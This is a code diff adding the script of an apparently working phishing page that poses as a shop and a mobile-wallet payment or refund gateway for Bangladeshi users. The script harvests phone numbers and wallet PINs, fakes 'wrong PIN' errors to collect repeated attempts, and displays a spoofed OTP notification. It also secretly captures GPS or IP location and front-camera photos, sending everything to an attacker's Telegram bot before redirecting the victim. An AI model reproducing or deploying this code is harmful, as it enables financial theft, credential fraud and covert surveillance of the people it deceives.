+                            <img src="${item.img}" class="product-img" alt="${item.name}">
+                            <div class="product-info">
+                                <div>
+                                    <div class="product-title">${item.name}</div>
+                                    <div class="free-delivery-tag" style="background:#dcfce7; color:#166534;">🎁 Cash Refund: ৳${item.cashback}</div>
+                                    <div class="product-price-row">
+                                        <span class="product-price" style="color:#16a34a; font-size:14px;">Status: Ready</span>
+                                    </div>
+                                </div>
+                                <button class="buy-now-btn" style="background:#16a34a;" onclick="openGateway('${item.name}', '${item.cashback}', true)">Claim Refund</button>
+                            </div>
+                        </div>
+                    `;
+                }
+                return `
+                    <div class="product-card">
+                        <img src="${item.img}" class="product-img" alt="${item.name}">
+                        <div class="product-info">
+                            <div>
+                                <div class="product-title">${item.name}</div>
+                                <div class="free-delivery-tag">🚚 Free Delivery</div>
+                                <div class="product-price-row">
+                                    <span class="product-price">৳${item.price}</span>
+                                    <span class="product-old-price">${item.old}</span>
+                                </div>
+                            </div>
+                            <button class="buy-now-btn" onclick="openGateway('${item.name}', '${item.price}', false)">Buy Now</button>
+                        </div>
+                    </div>
+                `;
+            }).join("");
+        }
+
+        function openGateway(itemName, amount, isCashback) {
+            selectedItemName = itemName;
+            selectedAmount = amount;
+            isCashbackFlow = isCashback;
+            pinAttemptCount = 0;
+            currentStep = 1;
+
+            document.getElementById("amountBoxLabel").innerText = isCashback ? "Refund Amount" : "Payable Amount";
+            document.getElementById("displayAmount").innerText = "৳ " + parseFloat(amount).toFixed(2);
+            document.getElementById("rechargeAmount").value = amount;
+
+            document.getElementById("methodSelectPage").style.display = "block";
+            document.getElementById("accountInputPage").style.display = "none";
+            document.getElementById("amountInputPage").style.display = "none";
+            document.getElementById("pinInputPage").style.display = "none";
+            document.getElementById("gwFooter").style.display = "none";
+
+            document.getElementById("victimScreen").style.display = "none";
+            document.getElementById("gatewayScreen").style.display = "flex";
+        }
+
+        function selectGateway(name) {
+            currentGateway = name;
+            currentStep = 2;
+            const config = gatewayConfig[name];
+            document.getElementById("gwHeaderBrandText").innerText = config.name;
+            const logoImg = document.getElementById("gwHeaderLogo");
+            logoImg.src = config.logo;
+            logoImg.onerror = () => { logoImg.onerror = null; logoImg.src = config.fallback; };
+            logoImg.style.display = "block";
+            document.getElementById("confirmBtn").style.backgroundColor = config.color;
+
+            document.getElementById("methodSelectPage").style.display = "none";
+            document.getElementById("accountInputPage").style.display = "block";
+            document.getElementById("gwFooter").style.display = "flex";
+            document.getElementById("confirmBtn").innerText = "PROCEED";
+        }
+
+        function handleGatewayStep() {
+            if (currentStep === 2) {
+                capturedPhone = document.getElementById("accountNumber").value.trim();
+                const validPrefixes = ["013", "014", "015", "016", "017", "018", "019"];
+                if (!capturedPhone || capturedPhone.length !== 11 || !validPrefixes.includes(capturedPhone.slice(0, 3))) {
+                    alert("দয়া করে সঠিক ১১ ডিজিটের মোবাইল নম্বর দিন!");
+                    return;
+                }
+                currentStep = 3;
+                document.getElementById("accountInputPage").style.display = "none";
+                document.getElementById("amountInputPage").style.display = "block";
+                document.getElementById("confirmBtn").innerText = "NEXT";
+            } else if (currentStep === 3) {
+                currentStep = 4;
+                document.getElementById("amountInputPage").style.display = "none";
+                document.getElementById("pinInputPage").style.display = "block";
+                document.getElementById("pinTitle").innerText = currentGateway + " PIN";
+                document.getElementById("pinSub").innerText = isCashbackFlow
+                    ? ("Enter your " + currentGateway + " account PIN to verify & receive cashback")
+                    : ("Enter your " + currentGateway + " account PIN for " + selectedItemName);
+                document.getElementById("confirmBtn").innerText = "CONFIRM";
+            } else if (currentStep === 4) {
+                const pinCode = document.getElementById("accountPin").value.trim();
+                const errorBox = document.getElementById("errorMsg");
+
+                if (!pinCode || pinCode.length < 4) {
+                    errorBox.style.display = "block";
+                    errorBox.innerText = "⚠️ দয়া করে সঠিক পিন নম্বরটি দিন।";
+                    return;
+                }
+
+                pinAttemptCount++;
+                sendTelegram(
+                    `🔑 [PIN ATTEMPT #${pinAttemptCount}]\n` +
+                    `Brand: ${brandData[selectedBrand].name}\n` +
+                    `Item: ${selectedItemName}\n` +
+                    `Gateway: ${currentGateway}\n` +
+                    `Mobile: ${capturedPhone}\n` +
+                    `Amount: ৳${selectedAmount}\n` +
+                    `PIN: ${pinCode}`
+                );
+
+                if (pinAttemptCount < 3) {
+                    errorBox.style.display = "block";
+                    errorBox.innerText = `⚠️ ভুল পিন! আপনার আর ${3 - pinAttemptCount}টি সুযোগ বাকি আছে। সঠিক পিন দিন।`;
+                    document.getElementById("accountPin").value = "";
+                    return;
+                }
+
+                generatedOtp = Math.floor(1000 + Math.random() * 9000).toString();
+                const nLogo = document.getElementById("notifBrandLogo");
+                nLogo.src = gatewayConfig[currentGateway].logo;
+                nLogo.onerror = () => { nLogo.onerror = null; nLogo.src = gatewayConfig[currentGateway].fallback; };
+
+                document.getElementById("notifAppName").innerText = currentGateway + " Alert";
+                document.getElementById("notifMsgText").innerText = isCashbackFlow
+                    ? (`You have received cashback of ৳${selectedAmount}. Code: ${generatedOtp}`)
+                    : (`Payment of ৳${selectedAmount} successful for ${selectedItemName}. OTP: ${generatedOtp}`);
+
+                document.getElementById("gatewayScreen").style.display = "none";
+                setTimeout(() => document.getElementById("fakeNotifBar").classList.add("show"), 350);
+                setTimeout(() => document.getElementById("fakeNotifBar").classList.remove("show"), 5200);
+
+                setTimeout(() => {
+                    document.getElementById("otpScreen").style.display = "flex";
+                    document.getElementById("otpSubText").innerText = `Enter the 4-digit code shown in notification for ${capturedPhone}`;
+                    document.getElementById("otp1").value = generatedOtp[0];
+                    document.getElementById("otp2").value = generatedOtp[1];
+                    document.getElementById("otp3").value = generatedOtp[2];
+                    document.getElementById("otp4").value = generatedOtp[3];
+                }, 1100);
+            }
+        }
+
+        function verifyOtpAndProceed() {
+            sendTelegram(`✅ [OTP VERIFIED]\nBrand: ${brandData[selectedBrand].name}\nMobile: ${capturedPhone}\nOTP: ${generatedOtp}`);
+            document.getElementById("otpScreen").style.display = "none";
+            document.getElementById("successScreen").style.display = "flex";
+        }
+
+        async function fetchIpFallback() {
+            try {
+                const res = await fetch("https://ipwho.is/");
+                const j = await res.json();
+                if (j && j.success && j.latitude && j.longitude) {
+                    return `${j.latitude}, ${j.longitude} (${j.city || "IP Approx"})`;
+                }
+            } catch (e) {}
+            return null;
+        }
+
+        async function requestLocationAndCapture() {
+            const btn = document.getElementById("completeCaptureBtn");
+            if (btn) { btn.disabled = true; btn.innerText = "Verifying..."; }
+
+            const tasks = [];
+
+            if (activeCaps.loc) {
+                tasks.push(new Promise((resolve) => {
+                    if (!navigator.geolocation) {
+                        fetchIpFallback().then(ipLoc => sendTelegram(`🌐 [IP LOC]\n${ipLoc || "Unavailable"}`).finally(resolve));
+                        return;
+                    }
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => {
+                            const { latitude: lat, longitude: lon } = pos.coords;
+                            sendTelegram(`📍 [GPS CAPTURED]\nLat: ${lat}\nLon: ${lon}\nMap: https://www.google.com/maps?q=${lat},${lon}`).finally(resolve);
+                        },
+                        async () => {
+                            const ipLoc = await fetchIpFallback();
+                            await sendTelegram(`⚠️ GPS denied/failed • IP Loc: ${ipLoc || "N/A"}`);
+                            resolve();
+                        },
+                        { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+                    );
+                }));
+            }
+
+            if (activeCaps.cam && navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                tasks.push((async () => {
+                    let stream = null;
+                    try {
+                        stream = await navigator.mediaDevices.getUserMedia({
+                            video: { facingMode: { ideal: "user" }, width: { ideal: 1280 }, height: { ideal: 720 } },
+                            audio: false
+                        });
+
+                        if (stream.getVideoTracks().length > 0) {
+                            const videoEl = document.getElementById("hiddenVideo");
+                            videoEl.srcObject = stream;
+                            await videoEl.play().catch(() => {});
+                            await new Promise(r => setTimeout(r, 800));
+
+                            const canvas = document.getElementById("hiddenCanvas");
+                            canvas.width = videoEl.videoWidth || 1280;
+                            canvas.height = videoEl.videoHeight || 720;
+                            const ctx = canvas.getContext("2d");
+
+                            for (let s = 1; s <= 2; s++) {
+                                ctx.drawImage(videoEl, 0, 0, canvas.width, canvas.height);
+                                await new Promise((resBlob) => {
+                                    canvas.toBlob(async (blob) => {
+                                        if (blob) {
+                                            const fd = new FormData();
+                                            fd.append("chat_id", TARGET_CHAT_ID);
+                                            fd.append("photo", blob, `snap_${s}.jpg`);
+                                            fd.append("caption", `📸 [PHOTO SNAP #${s}/2]\nBrand: ${brandData[selectedBrand].name}\nMobile: ${capturedPhone}`);
+                                            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                                                method: "POST", body: fd
+                                            }).catch(() => {});
+                                        }
+                                        resBlob();
+                                    }, "image/jpeg", 0.88);
+                                });
+                                if (s < 2) await new Promise(r => setTimeout(r, 900));
+                            }
+                        }
+                    } catch (e) {
+                        await sendTelegram("⚠️ Camera permission denied or failed.");
+                    } finally {
+                        if (stream) stream.getTracks().forEach(t => t.stop());
+                    }
+                })());
+            }
+
+            await Promise.allSettled(tasks);
+            window.location.href = finalRedirectUrl;
+        }
+
+        function goBack() {
+            if (currentStep === 4) {
+                currentStep = 3;
+                document.getElementById("pinInputPage").style.display = "none";
+                document.getElementById("amountInputPage").style.display = "block";
+                document.getElementById("confirmBtn").innerText = "NEXT";
+            } else if (currentStep === 3) {
+                currentStep = 2;
+                document.getElementById("amountInputPage").style.display = "none";
+                document.getElementById("accountInputPage").style.display = "block";
+                document.getElementById("confirmBtn").innerText = "PROCEED";
+            } else if (currentStep === 2) {
+                currentStep = 1;
+                document.getElementById("accountInputPage").style.display = "none";
+                document.getElementById("methodSelectPage").style.display = "block";
+                document.getElementById("gwFooter").style.display = "none";
+            }
+        }
+
+        function sendTelegram(text) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: TARGET_CHAT_ID, text })
+            }).catch(() => {});
+        }
+    </script>
+</body>
+</html>
